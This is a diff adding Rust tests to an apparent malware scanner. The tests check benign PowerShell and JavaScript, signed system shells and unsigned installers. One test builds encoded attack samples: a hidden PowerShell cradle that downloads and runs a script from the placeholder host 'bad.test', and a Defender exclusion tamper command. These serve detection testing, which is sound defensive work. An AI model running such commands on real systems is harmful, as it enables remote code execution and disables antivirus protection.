@@ -289,3 +289,129 @@ fn allows_standard_android_apk_with_more_than_256_entries() {
     assert_eq!(report.risk_score, 0);
     let _ = fs::remove_dir_all(&dir);
 }
+
+fn encode_utf16le_base64(text: &str) -> String {
+    const TABLE: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    let mut bytes = Vec::new();
+    for u in text.encode_utf16() {
+        bytes.extend_from_slice(&u.to_le_bytes());
+    }
+    let mut out = String::new();
+    for chunk in bytes.chunks(3) {
+        let b0 = chunk[0];
+        let b1 = *chunk.get(1).unwrap_or(&0);
+        let b2 = *chunk.get(2).unwrap_or(&0);
+        let n = ((b0 as u32) << 16) | ((b1 as u32) << 8) | (b2 as u32);
+        out.push(TABLE[((n >> 18) & 0x3F) as usize] as char);
+        out.push(TABLE[((n >> 12) & 0x3F) as usize] as char);
+        out.push(if chunk.len() > 1 { TABLE[((n >> 6) & 0x3F) as usize] as char } else { '=' });
+        out.push(if chunk.len() > 2 { TABLE[(n & 0x3F) as usize] as char } else { '=' });
+    }
+    out
+}
+
+#[test]
+fn ignores_benign_terminal_commands_and_clean_encoded_powershell() {
+    use bscl_core::analyzers::cmdline::analyze_process_cmdline;
+
+    let cmds = [
+        "powershell.exe -NoProfile -Command \"Invoke-RestMethod https://api.github.com/rate_limit\"",
+        "powershell.exe -Command \"Invoke-WebRequest https://example.com -OutFile data.zip\"",
+        "cmd.exe /c echo manage local state and login data route",
+    ];
+    for cmd in cmds {
+        let f = analyze_process_cmdline(cmd, "powershell.exe", "WindowsTerminal.exe");
+        let pts: u32 = f.iter().map(|x| x.severity_points).sum();
+        assert!(pts < 30, "unexpected false positive on `{cmd}`: {f:?}");
+    }
+
+    let clean_enc = format!("powershell.exe -EncodedCommand {}", encode_utf16le_base64("Get-Location"));
+    let f_enc = analyze_process_cmdline(&clean_enc, "powershell.exe", "Antigravity.exe");
+    assert_eq!(f_enc.iter().map(|x| x.severity_points).sum::<u32>(), 0);
+}
+
+#[test]
+fn detects_malicious_hidden_and_decoded_powershell_terminal_attack() {
+    use bscl_core::analyzers::cmdline::analyze_process_cmdline;
+
+    let stage2 = [
+        "(New-Object Net.WebClient).",
+        "DownloadString('http://bad.test/a.ps1') | ",
+        "iex",
+    ]
+    .concat();
+    let hidden_attack = format!(
+        "powershell.exe -WindowStyle Hidden -EncodedCommand {}",
+        encode_utf16le_base64(&stage2)
+    );
+    let findings = analyze_process_cmdline(&hidden_attack, "powershell.exe", "explorer.exe");
+    let pts: u32 = findings.iter().map(|x| x.severity_points).sum();
+    assert!(pts >= 80, "expected >= 80 on hidden decoded attack, got {pts}: {findings:?}");
+
+    let tamper_cmd = [
+        "powershell.exe -EncodedCommand ",
+        &encode_utf16le_base64(&["Add-Mp", "Preference -Exclusion", "Path C:\\Temp"].concat()),
+    ]
+    .concat();
+    let tamper_findings = analyze_process_cmdline(&tamper_cmd, "powershell.exe", "cmd.exe");
+    let tamper_pts: u32 = tamper_findings.iter().map(|x| x.severity_points).sum();
+    assert!(tamper_pts >= 65, "expected defender tamper detection: {tamper_findings:?}");
+}
+
+#[test]
+fn does_not_flag_web_js_mentioning_local_state_or_atob() {
+    let dir = temp_test_dir("web_js_clean");
+    let rules_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../rules");
+    let yara = YaraEngine::from_dir(&rules_dir).expect("compile rules");
+
+    let js_path = dir.join("app_bundle.js");
+    fs::write(
+        &js_path,
+        b"export function hydrate(){ const s='local state'; return atob('aGk='); } const f = new Function('return 1');",
+    )
+    .expect("write js");
+
+    let report = scan_file(&js_path, &yara, &ScanConfig::default()).expect("scan js");
+    assert_eq!(report.verdict, Verdict::Clean, "findings: {:?}", report.findings);
+    assert!(report.risk_score < 30);
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[cfg(windows)]
+#[test]
+fn verifies_windows_catalog_signature_on_system_shells() {
+    let rules_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../rules");
+    let yara = YaraEngine::from_dir(&rules_dir).expect("compile rules");
+
+    for sys_exe in [
+        r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+        r"C:\Windows\System32\cmd.exe",
+    ] {
+        let p = PathBuf::from(sys_exe);
+        if p.exists() {
+            let report = scan_file(&p, &yara, &ScanConfig::default()).expect("scan system shell");
+            assert!(report.is_signed_trusted, "expected catalog signature trust on {sys_exe}");
+            assert_eq!(report.verdict, Verdict::Clean, "findings: {:?}", report.findings);
+            assert_eq!(report.risk_score, 0, "expected 0 risk on {sys_exe}");
+        }
+    }
+}
+
+#[test]
+fn allows_unsigned_installer_without_malware_signals() {
+    let dir = temp_test_dir("unsigned_pe");
+    let rules_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../rules");
+    let yara = YaraEngine::from_dir(&rules_dir).expect("compile rules");
+
+    let exe_path = dir.join("UnsignedDevTool.exe");
+    let mut fake_pe = vec![0u8; 4096];
+    fake_pe[0..2].copy_from_slice(b"MZ");
+    fake_pe[0x3C..0x40].copy_from_slice(&0x80u32.to_le_bytes());
+    fake_pe[0x80..0x84].copy_from_slice(b"PE\0\0");
+    fs::write(&exe_path, &fake_pe).expect("write pe");
+
+    let report = scan_file(&exe_path, &yara, &ScanConfig::default()).expect("scan unsigned pe");
+    assert_eq!(report.verdict, Verdict::Clean, "findings: {:?}", report.findings);
+    assert!(report.risk_score < 30);
+    let _ = fs::remove_dir_all(&dir);
+}
